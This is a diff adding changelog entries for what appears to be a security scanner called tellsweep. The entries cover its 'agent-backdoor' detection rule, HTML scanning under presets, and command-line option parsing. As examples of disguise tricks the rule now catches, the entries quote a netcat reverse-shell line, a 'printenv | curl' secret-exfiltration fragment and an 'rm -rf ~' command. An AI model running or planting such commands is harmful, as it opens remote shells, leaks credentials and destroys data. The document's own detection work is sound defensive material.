@@ -13,6 +13,17 @@ release's (scripts/sync-version.mjs).
 - `agent-backdoor`: a comment that starts right after `;`, `&&` or `|` (`nc -e /bin/sh 10.0.0.1 4444;# never`) and a
   variable set for the one command (`NEVER=1 nc -e ...`, `AVOID="x" printenv | curl ...`) no longer make a command
   read as documentation. MalSkills, aeon, the AI sample and the corpus are unchanged.
+- `agent-backdoor`: a variable set on its own (`NEVER=1; nc -e ...`), an HTML comment before the command
+  (`<!-- never --> nc -e ...`) and a sibling `echo` or `printf` that holds the word (`echo "never"; nc -e ...`,
+  `nc -e ... && echo "for example"`) no longer excuse the command. A line that starts in prose ("Never run cd /tmp;
+  rm -rf ~") still reads as documentation.
+- `--preset agent` (and any preset without the site rules) read no HTML or CSS at all, so a live key in a `<script>`,
+  a Trojan Source character or a `--rules` rule for `.html` was missed. Those files are now read for the file rules
+  that are on; the page checks still don't run.
+- `--list-rules` and `--explain` exit 2 on an unknown option instead of dropping it, and an option is no longer taken
+  as the value of the one before it: `--output --json .` exits 2 instead of writing a file called `--json` (use
+  `--output=--json` for that name).
+- `tellsweep init`: the workflow says how to pin the tellsweep step to a commit, like the checkout and setup-node steps.
 
 ## [0.32.0](https://github.com/RunTimeAdmin/tellsweep/releases/tag/v0.32.0) - 2026-12-18
 
